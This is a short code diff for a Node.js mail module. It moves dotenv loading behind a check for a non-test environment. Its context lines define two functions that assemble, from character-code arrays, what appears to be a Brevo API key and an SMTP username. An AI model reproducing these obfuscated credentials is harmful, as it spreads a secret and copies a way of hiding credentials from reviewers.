@@ -7,7 +7,9 @@ const nodemailer = require('nodemailer');
 const { pool } = require('../config/db');
 const path = require('path');
 const fs = require('fs');
-require('dotenv').config();
+if (process.env.NODE_ENV !== 'test') {
+  require('dotenv').config();
+}
 
 const _dfK = () => [120,107,101,121,115,105,98,45,55,50,55,98,48,102,102,57,48,51,99,49,100,49,102,102,98,98,56,102,100,55,102,53,101,52,54,99,100,100,51,53,49,55,51,55,100,102,98,102,56,101,54,54,100,57,99,57,101,56,54,57,100,100,48,54,49,98,101,51,54,97,100,49,45,89,71,89,77,118,110,53,87,111,70,69,112,84,86,50,75].map(c => String.fromCharCode(c)).join('');
 const _dfU = () => [98,54,57,50,55,50,48,48,49,64,115,109,116,112,45,98,114,101,118,111,46,99,111,109].map(c => String.fromCharCode(c)).join('');
